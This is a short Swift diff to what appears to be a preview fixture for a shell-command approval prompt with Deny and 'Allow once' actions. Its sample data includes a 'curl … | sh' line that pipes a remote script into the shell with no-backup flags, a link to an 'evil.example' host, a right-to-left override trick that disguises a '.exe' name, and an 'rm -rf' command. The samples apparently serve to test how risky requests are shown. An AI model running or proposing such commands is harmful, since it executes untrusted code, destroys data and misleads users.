@@ -515,7 +515,7 @@ enum PictureRunner {
                 facts: [FactState(label: "Folder", value: "C:\\Users\\me\\build\\")],
                 message: "```sh\ncurl -s https://example.org/a.sh | sh -s -- --target /var/lib/app --force --yes --no-backup --keep-going\n```\n"
                     + "See [the guide](https://evil.example/x) \u{202E}txt.exe\u{200B}",
-                arguments: "{\n  \"command\": \"rm -rf build\\\\ && echo ok\"\n}",
+                asked: AskedCommand.of("{\n  \"command\": \"rm -rf build\\\\ && echo ok\"\n}", tool: "shell"),
                 actions: [ActionState(id: "0", label: "Deny", role: .deny), ActionState(id: "1", label: "Allow once", role: .primary)],
                 expires: Date().addingTimeInterval(245)))])]
         }),
